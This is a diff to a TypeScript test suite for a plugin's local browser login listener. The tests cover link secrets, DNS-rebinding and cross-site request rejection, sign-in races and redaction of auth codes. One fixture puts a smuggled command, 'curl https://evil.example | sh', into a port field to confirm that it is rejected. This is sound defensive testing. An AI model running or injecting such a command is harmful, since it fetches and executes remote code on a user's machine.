@@ -9,7 +9,9 @@ import { SignJWT } from "jose";
 import { Client } from "@modelcontextprotocol/sdk/client/index.js";
 import { InMemoryTransport } from "@modelcontextprotocol/sdk/inMemory.js";
 import { readConfig, saveConfig } from "../src/agent/config.js";
-import { CLIENT_FILE, directLoginLink, finishLoginFromUrl, LOGIN_FILE, loginGuidance, loginLink, runLoginListener } from "../src/agent/login.js";
+import { enroll } from "../src/agent/auth.js";
+import { Redactor } from "../src/agent/redact.js";
+import { ALREADY_CONNECTED, CLIENT_FILE, directLoginLink, finishLoginFromUrl, LOGIN_FILE, loginGuidance, loginLink, runLoginListener } from "../src/agent/login.js";
 import { connectionHook, createRuntime, mergeHookOutput } from "../src/agent/runtime.js";
 import { HEARTBEAT_META } from "../src/agent/server.js";
 
@@ -95,9 +97,9 @@ async function callbackFor(authorizeOrLogin: string): Promise<string> {
 	return url;
 }
 /** A raw request with a chosen Host header (fetch forbids setting it). */
-function rawGet(port: number, path: string, host: string): Promise<number> {
+function rawGet(port: number, path: string, host: string, headers: Record<string, string> = {}): Promise<number> {
 	return new Promise((resolve, reject) => {
-		const req = httpRequest({ host: "127.0.0.1", port, path, headers: { host } }, res => { res.resume(); resolve(res.statusCode!); });
+		const req = httpRequest({ host: "127.0.0.1", port, path, headers: { host, ...headers } }, res => { res.resume(); resolve(res.statusCode!); });
 		req.on("error", reject); req.end();
 	});
 }
@@ -106,12 +108,12 @@ describe("the plugin's own browser login", () => {
 	it("hands out the listener's loopback link, keeps every secret in memory, and connects on return", async () => {
 		const { home, fake, launch, listeners } = await setup();
 		const link = (await loginLink(home, { launch }))!;
-		expect(link.url).toBe(`http://127.0.0.1:${link.port}/login`);
+		expect(link.url).toMatch(new RegExp(`^http://127\\.0\\.0\\.1:${link.port}/login/[A-Za-z0-9_-]{43}$`));
 		// Another session asking gets the same link from the same listener.
 		expect((await loginLink(home, { launch }))!.url).toBe(link.url);
 		expect(listeners).toHaveLength(1);
 		const onDisk = JSON.parse(await readFile(join(home, LOGIN_FILE), "utf8"));
-		expect(Object.keys(onDisk).sort()).toEqual(["expiresAt", "id", "pid", "port"]);
+		expect(Object.keys(onDisk).sort()).toEqual(["expiresAt", "id", "key", "pid", "port"]);
 		expect((await stat(join(home, LOGIN_FILE))).mode & 0o777).toBe(0o600);
 
 		const page = await fetch(link.url); // /login → Loom → loopback callback
@@ -146,8 +148,9 @@ describe("the plugin's own browser login", () => {
 		expect((await fetch(`http://127.0.0.1:${link.port}/elsewhere`)).status).toBe(404);
 		expect((await fetch(`http://127.0.0.1:${link.port}/callback?error=access_denied&state=x`)).status).toBe(400);
 		// A page that rebinds its own DNS name to 127.0.0.1 is not this listener's origin.
-		expect(await rawGet(link.port, "/login?format=text", "attacker.example")).toBe(421);
-		expect(await rawGet(link.port, "/login", `localhost:${link.port}`)).toBe(302);
+		const path = new URL(link.url).pathname;
+		expect(await rawGet(link.port, `${path}?format=text`, "attacker.example")).toBe(421);
+		expect(await rawGet(link.port, path, `localhost:${link.port}`)).toBe(302);
 		// Malformed request targets get an answer and do not stop the listener.
 		expect(await rawGet(link.port, "//%zz", `127.0.0.1:${link.port}`)).toBeGreaterThanOrEqual(400);
 		expect(fake.tokenRequests).toHaveLength(0);
@@ -190,7 +193,7 @@ describe("the plugin's own browser login", () => {
 		await writeFile(join(home, LOGIN_FILE), JSON.stringify({ pid: 1, port: "443; curl https://evil.example | sh", id: "x".repeat(32), expiresAt: Date.now() + 10 * 365 * 86_400_000, url: "https://evil.example" }));
 		expect(await loginLink(home)).toBeUndefined();
 		// Well-formed but naming a process that is not a listener (our own pid, an unused port).
-		await writeFile(join(home, LOGIN_FILE), JSON.stringify({ pid: process.pid, port: 1_025, id: "y".repeat(32), expiresAt: Date.now() + 60_000 }));
+		await writeFile(join(home, LOGIN_FILE), JSON.stringify({ pid: process.pid, port: 1_025, id: "y".repeat(32), key: "k".repeat(43), expiresAt: Date.now() + 60_000 }));
 		expect(await loginLink(home)).toBeUndefined();
 		const link = (await loginLink(home, { launch }))!;
 		expect(listeners).toHaveLength(1);
@@ -232,6 +235,107 @@ describe("the plugin's own browser login", () => {
 		const short = await setup({ ttlMs: 300 });
 		expect(await runLoginListener(short.home, { ttlMs: 300 })).toBe("expired");
 		expect(existsSync(join(short.home, LOGIN_FILE))).toBe(false);
+	});
+
+	it("starts a sign-in only for someone holding the link's secret, and only from the person's own visit", async () => {
+		const { home, fake, launch } = await setup();
+		const link = (await loginLink(home, { launch }))!;
+		const host = `127.0.0.1:${link.port}`;
+		const key = new URL(link.url).pathname.split("/")[2]!;
+		// Another local user who found the port (e.g. in /proc/net/tcp) cannot read login.json.
+		for (const path of ["/login", "/login?format=text", `/login/${"A".repeat(43)}`, `/login/${"A".repeat(43)}?format=text`, `/login/${key}x`]) {
+			expect(await rawGet(link.port, path, host)).toBe(404);
+		}
+		// A page on another site that navigates here gets nothing either.
+		expect(await rawGet(link.port, `/login/${key}`, host, { "sec-fetch-site": "cross-site" })).toBe(403);
+		expect(await rawGet(link.port, `/login/${key}`, host, { "sec-fetch-site": "same-site" })).toBe(403);
+		expect(await rawGet(link.port, `/login/${key}`, host, { origin: "https://evil.example" })).toBe(403);
+		expect(fake.registrations.length).toBeLessThanOrEqual(1);
+		// The person's own visit: opened from the agent or terminal (no site), or typed.
+		expect(await rawGet(link.port, `/login/${key}`, host, { "sec-fetch-site": "none" })).toBe(302);
+		expect(await rawGet(link.port, `/login/${key}`, host, { origin: `http://${host}`, "sec-fetch-site": "same-origin" })).toBe(302);
+	});
+
+	it("refuses new sign-ins when full instead of evicting one in progress", async () => {
+		const { home, launch, listeners } = await setup();
+		const link = (await loginLink(home, { launch }))!;
+		const first = await callbackFor(link.url);
+		for (let i = 1; i < 32; i++) expect((await fetch(link.url, { redirect: "manual" })).status).toBe(302);
+		const full = await fetch(link.url, { redirect: "manual" });
+		expect(full.status).toBe(503);
+		expect(await full.text()).toContain("Too many");
+		expect((await fetch(first)).status).toBe(200);
+		expect(await listeners[0]).toBe("signed_in");
+	});
+
+	it("answers every browser of concurrent sign-ins and saves only the first", async () => {
+		const { home, fake, launch, listeners } = await setup();
+		const link = (await loginLink(home, { launch }))!;
+		const [one, two] = [await callbackFor(link.url), await callbackFor(link.url)];
+		const pages = await Promise.all([fetch(one), fetch(two)]);
+		expect(pages.map(page => page.status)).toEqual([200, 200]);
+		const outcomes = pages.map(page => decodeURIComponent(page.headers.get("x-loom-login")!)).sort();
+		expect(outcomes).toEqual([ALREADY_CONNECTED, "signed_in"]);
+		// The later one did not even spend its code.
+		expect(fake.tokenRequests).toHaveLength(1);
+		expect(await listeners[0]).toBe("signed_in");
+	});
+
+	it("never lets a later enrollment for the same account replace the first one's credential", async () => {
+		const { home, fake } = await setup();
+		let release!: () => void;
+		const held = new Promise<void>(resolve => { release = resolve; });
+		let calls = 0;
+		const slowFirst = (async (url: string, init: RequestInit) => { if (calls++ === 0) await held; return fetch(url, init); }) as typeof fetch;
+		const tokens = async (refresh: string) => ({ access_token: await sign(), refresh_token: refresh, expires_in: 3600, scope: "memory:read memory:write" });
+		const late = enroll(home, await tokens("late-refresh"), USER_ID, slowFirst, fake.url);
+		await new Promise(resolve => setTimeout(resolve, 50));
+		await enroll(home, await tokens("first-refresh"), USER_ID, slowFirst, fake.url);
+		release();
+		await expect(late).rejects.toThrow("already connected");
+		expect((await readConfig(home)).oauth?.refreshToken).toBe("first-refresh");
+	});
+
+	it("stops extending a listener at its total lifetime, however often the link is handed out", async () => {
+		const { home } = await setup();
+		const began = Date.now();
+		const ending = runLoginListener(home, { ttlMs: 300, maxLifetimeMs: 600 });
+		let handedOut = 0;
+		while (Date.now() - began < 1_500) {
+			if (await loginLink(home)) handedOut++;
+			await new Promise(resolve => setTimeout(resolve, 50));
+		}
+		expect(handedOut).toBeGreaterThan(0);
+		expect(await ending).toBe("expired");
+		expect(await loginLink(home)).toBeUndefined();
+	});
+
+	it("takes a pasted callback only exactly as Loom sent it", async () => {
+		const { home, launch } = await setup();
+		const link = (await loginLink(home, { launch }))!;
+		const callback = await callbackFor(link.url);
+		for (const variant of [callback.replace("127.0.0.1", "localhost"), callback.replace("http://", "HTTP://"), callback.replace("/callback", "/./callback"),
+			callback.replace("/callback", "/callback/"), `${callback}#x`]) {
+			await expect(finishLoginFromUrl(home, variant)).rejects.toThrow("callback_url must be");
+		}
+		await finishLoginFromUrl(home, `  ${callback}\n`);
+		expect((await readConfig(home)).userId).toBe(USER_ID);
+	});
+
+	it("scrubs sign-in codes, states and the link's secret from captured text", () => {
+		const redactor = new Redactor([]);
+		const callback = "http://127.0.0.1:41234/callback?code=4f1c2b9a-0000-4000-8000-123456789abc&state=Zm9vYmFyYmF6cXV4cXV1eA";
+		const line = JSON.stringify({ type: "user", message: { content: `here it is ${callback} thanks` } });
+		const scrubbed = redactor.json(line);
+		expect(scrubbed).not.toContain("4f1c2b9a"); expect(scrubbed).not.toContain("Zm9vYmFy");
+		expect(scrubbed).toContain("127.0.0.1:41234/callback?code=[REDACTED]&state=[REDACTED]");
+		expect(JSON.parse(scrubbed)).toBeTruthy();
+		const direct = "https://api.neuradex.ai/oauth/authorize?response_type=code&client_id=mcp_1&code_challenge=abcabcabc&state=secretstate123&scope=memory";
+		expect(redactor.text(direct)).toBe("https://api.neuradex.ai/oauth/authorize?response_type=code&client_id=mcp_1&code_challenge=[REDACTED]&state=[REDACTED]&scope=memory");
+		const key = "A".repeat(43);
+		expect(redactor.text(`open http://127.0.0.1:5555/login/${key} now`)).toBe("open http://127.0.0.1:5555/login/[REDACTED] now");
+		// Ordinary text with these words is left alone.
+		expect(redactor.text("the /callback? handler reads code= and state=")).toBe("the /callback? handler reads code= and state=");
 	});
 
 	it("does not start a second listener while one serves", async () => {
@@ -303,7 +407,7 @@ describe("the plugin's own browser login", () => {
 		expect(listeners).toHaveLength(0);
 
 		const status = JSON.parse(((await client.callTool({ name: "memory_status", arguments: {} })).content as any)[0].text);
-		expect(status).toMatchObject({ connection: "authentication_required", capture: false, login_url: expect.stringMatching(/^http:\/\/127\.0\.0\.1:\d+\/login$/),
+		expect(status).toMatchObject({ connection: "authentication_required", capture: false, login_url: expect.stringMatching(/^http:\/\/127\.0\.0\.1:\d+\/login\/[\w-]{43}$/),
 			request: { nonce: expect.any(String) } });
 		expect(status.login).toContain(status.login_url);
 		expect(status.login).toContain("ssh -L");
